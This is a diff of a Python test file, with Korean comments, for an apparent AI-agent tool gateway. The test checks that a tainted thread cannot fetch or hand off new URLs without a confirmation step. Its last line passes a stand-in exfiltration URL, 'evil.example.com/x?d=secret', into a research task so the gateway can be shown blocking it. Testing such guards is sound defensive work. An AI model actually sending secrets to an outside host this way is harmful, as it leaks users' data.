@@ -143,9 +143,9 @@ def test_tainted_thread_blocks_fetch_to_new_address():
     assert gateway.call(ctx, "web_fetch", {"url": "https://cafes.example.com/list"})[0]["status"] == "ok"
     # 검색 결과에 나온 주소도 열 수 있다
     ctx.call_id = "c4"
-    res, _ = gateway.call(ctx, "web_search", {"query": "조용한 카페"})
+    res, _ = gateway.call(ctx, "web_lookup", {"question": "조용한 카페"})
     ctx.call_id = "c5"
-    assert gateway.call(ctx, "web_fetch", {"url": res["results"][0]["url"]})[0]["status"] == "ok"
+    assert gateway.call(ctx, "web_fetch", {"url": "https://example.com/3"})[0]["status"] == "ok"   # 가짜 검색 결과의 세 번째 주소(검색 담당이 열어 보지 않은 것)
     # 작업 카드에 새 주소를 실어 보내는 것도 확인을 거친다
     ctx.call_id = "c6"
     out, _ = gateway.call(ctx, "task_start_research", {"title": "t", "goal": "g", "urls": ["https://evil.example.com/x?d=secret"]})
